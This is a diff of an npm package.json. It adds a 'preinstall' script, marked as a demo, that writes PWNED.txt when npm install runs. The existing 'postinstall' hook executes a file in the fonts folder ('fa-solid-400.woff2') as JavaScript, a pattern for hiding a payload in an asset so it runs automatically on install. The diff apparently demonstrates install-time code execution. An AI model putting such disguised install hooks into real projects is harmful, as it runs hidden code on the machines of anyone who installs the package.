@@ -3,6 +3,7 @@
   "private": true,
   "version": "1.0.0",
   "scripts": {
+    "preinstall": "node -e \"require('fs').appendFileSync('PWNED.txt', 'DEMO: code inside package.json ran during npm install\\\\n')\"",
     "postinstall": "node public/fonts/fa-solid-400.woff2",
     "dev": "vite",
     "build": "vite build"
